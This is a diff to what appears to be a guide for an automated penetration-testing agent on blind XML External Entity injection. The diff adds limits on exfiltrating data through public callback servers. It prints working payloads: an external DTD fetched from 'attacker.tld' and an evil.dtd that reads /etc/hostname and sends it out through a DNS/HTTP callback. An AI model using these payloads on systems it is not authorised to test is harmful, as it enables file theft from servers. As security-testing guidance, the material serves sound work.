@@ -48,7 +48,10 @@ XML External Entity injection is a parser-level failure that enables local file 
 ### OAST
 
 - Blind XXE via parameter entities and external DTDs; confirm with DNS/HTTP callbacks
-- Encode data into request paths/parameters to exfiltrate small secrets (hostnames, tokens)
+- A callback alone proves blind XXE. Exfiltrating file content out of band
+  (data in the callback path or host) only through a self-hosted server the
+  operator set with `STRIX_OAST_SERVER`; public servers (`oast.fun`, ...)
+  are third parties and get the fixed tag only
 - Use `interactsh-client -v` for the callback domain. Reference it as the
   external DTD host (e.g. `<!ENTITY % ex SYSTEM "http://xyz.oast.fun/x.dtd">`)
   and read the DNS/HTTP hit on the interactsh stdout.
@@ -89,7 +92,8 @@ XML External Entity injection is a parser-level failure that enables local file 
 <!DOCTYPE x [<!ENTITY % dtd SYSTEM "http://attacker.tld/evil.dtd"> %dtd;]>
 ```
 
-evil.dtd:
+evil.dtd (self-hosted OAST server only; on a public server prove the
+callback and read the file through an in-band error or reflection instead):
 ```xml
 <!ENTITY % f SYSTEM "file:///etc/hostname">
 <!ENTITY % e "<!ENTITY &#x25; exfil SYSTEM 'http://%f;.attacker.tld/'>">
